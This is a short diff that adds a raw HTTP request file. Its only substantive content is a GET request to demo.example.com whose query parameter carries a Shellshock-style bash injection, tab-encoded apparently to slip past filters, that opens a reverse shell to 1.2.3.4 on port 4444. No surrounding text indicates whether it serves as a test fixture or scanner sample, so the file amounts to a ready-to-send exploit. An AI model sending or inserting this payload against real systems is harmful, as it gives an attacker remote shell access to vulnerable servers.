@@ -1,0 +1,4 @@
+GET /a?data=()%09{%09:;};%09bash%09-i%09>%26%09/dev/tcp/1.2.3.4/4444%090>%261 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
